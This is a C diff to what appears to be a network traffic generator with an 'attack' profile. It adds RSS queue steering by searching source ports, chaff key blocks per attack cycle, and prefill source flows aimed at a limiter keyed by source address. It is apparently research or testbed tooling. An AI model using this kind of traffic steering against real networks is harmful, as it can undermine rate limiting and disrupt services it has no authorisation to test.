@@ -39,6 +39,29 @@ struct flow_tuple target_tuple(const struct tg_options *opts, const struct rss_c
 	return target;
 }
 
+// Moves the target's source port up from --sport until RSS maps the target to the requested
+// queue. The limiter keys on the source address, so the port only selects the queue.
+static int steer_target(const struct tg_options *opts, const struct rss_config *rss,
+		struct flow_tuple *target) {
+	const uint32_t first = 1024;
+	const uint32_t count = 65536 - first;
+	uint32_t start = opts->base_sport >= first ? opts->base_sport - first : 0;
+
+	for (uint32_t step = 0; step < count; step++) {
+		uint16_t sport_be = htons((uint16_t)(first + (start + step) % count));
+		uint32_t queue = rss_predict_queue(rss, target->saddr_be, target->daddr_be, sport_be,
+				target->dport_be);
+
+		if ((int)queue == opts->target_queue) {
+			target->sport_be = sport_be;
+			target->predicted_queue = queue;
+			return 0;
+		}
+	}
+	fprintf(stderr, "No target source port maps to queue %d\n", opts->target_queue);
+	return -1;
+}
+
 // The protocol's minimum size is also its default, which keeps the original 16-byte payload.
 static int resolve_packet_size(struct tg_options *opts) {
 	uint32_t minimum;
@@ -71,6 +94,8 @@ int main(int argc, char **argv) {
 		.warmup_pkts = 11,
 		.retry_pkts = 1,
 		.deadline_ms = 900,
+		.prefill_pkts = 1,
+		.cycles = 1,
 		.timing = {
 			.trials = 200,
 			.timeout_ms = 250,
@@ -87,7 +112,9 @@ int main(int argc, char **argv) {
 	const struct traffic_profile *chaff_profile;
 	struct rss_config rss = {};
 	struct flow_tuple *tuples = NULL;
+	struct flow_tuple *prefill = NULL;
 	struct flow_tuple target;
+	struct tg_options chaff_opts;
 	int is_attack = 0;
 	int result;
 
@@ -137,40 +164,58 @@ int main(int argc, char **argv) {
 			fprintf(stderr, "Attack profile requires a valid --rss-file\n");
 			return EXIT_FAILURE;
 		}
-		if (opts.target_queue >= 0 && (uint32_t)opts.target_queue != target.predicted_queue) {
-			fprintf(stderr, "Target tuple maps to queue %u, not requested queue %d\n",
-					target.predicted_queue, opts.target_queue);
+		if (opts.target_queue >= 0 && (uint32_t)opts.target_queue != target.predicted_queue &&
+				steer_target(&opts, &rss, &target) != 0)
+			return EXIT_FAILURE;
+		opts.target_queue = (int)target.predicted_queue;
+		if (opts.during_pkts > opts.num_keys) {
+			fprintf(stderr, "--during-pkts must not exceed --keys\n");
 			return EXIT_FAILURE;
 		}
-		opts.target_queue = (int)target.predicted_queue;
+		if ((uint64_t)opts.num_keys * opts.cycles > MAX_SOURCE_KEYS) {
+			fprintf(stderr, "--keys times --cycles exhausts the chaff source range\n");
+			return EXIT_FAILURE;
+		}
 	}
 
-	tuples = calloc(opts.num_keys, sizeof(*tuples));
-	if (!tuples) {
+	// Every attack cycle has its own block of chaff keys
+	chaff_opts = opts;
+	if (is_attack)
+		chaff_opts.num_keys = opts.num_keys * opts.cycles;
+	tuples = calloc(chaff_opts.num_keys, sizeof(*tuples));
+	if (is_attack && opts.prefill_sources)
+		prefill = calloc(opts.prefill_sources, sizeof(*prefill));
+	if (!tuples || (is_attack && opts.prefill_sources && !prefill)) {
 		perror("calloc tuples");
-		return EXIT_FAILURE;
+		result = -1;
+		goto out;
 	}
-	if ((is_attack ? chaff_profile : profile)->generate_tuples(&opts, &rss, tuples) < 0) {
-		free(tuples);
-		return EXIT_FAILURE;
-	}
+	result = (is_attack ? chaff_profile : profile)->generate_tuples(&chaff_opts, &rss, tuples);
+	if (result == 0 && prefill)
+		result = generate_prefill_tuples(&opts, &rss, prefill);
+	if (result != 0)
+		goto out;
 
 	if (opts.dry_run) {
 		if (is_attack) {
 			printf("target:\n");
 			print_tuple(0, &target);
+			if (prefill)
+				printf("prefill:\n");
+			for (uint32_t i = 0; prefill && i < opts.prefill_sources; i++)
+				print_tuple(i, &prefill[i]);
 			printf("chaff:\n");
 		}
-		for (uint32_t i = 0; i < opts.num_keys; i++)
+		for (uint32_t i = 0; i < chaff_opts.num_keys; i++)
 			print_tuple(i, &tuples[i]);
-		free(tuples);
-		return EXIT_SUCCESS;
+		goto out;
 	}
 
 	if (is_attack) {
 		struct attack_result attack_result;
 
-		result = net_transmit_attack(&opts, &target, tuples, opts.num_keys, &attack_result);
+		result = net_transmit_attack(&opts, &target, prefill, opts.prefill_sources, tuples,
+				opts.num_keys, &attack_result);
 		if (write_attack_summary(&opts, &attack_result) != 0)
 			result = -1;
 	} else {
@@ -180,6 +225,8 @@ int main(int argc, char **argv) {
 		if (result == 0 && write_workload_summary(&opts, &workload_result, tuples, opts.num_keys))
 			result = -1;
 	}
+out:
+	free(prefill);
 	free(tuples);
 	return result == 0 ? EXIT_SUCCESS : EXIT_FAILURE;
 }
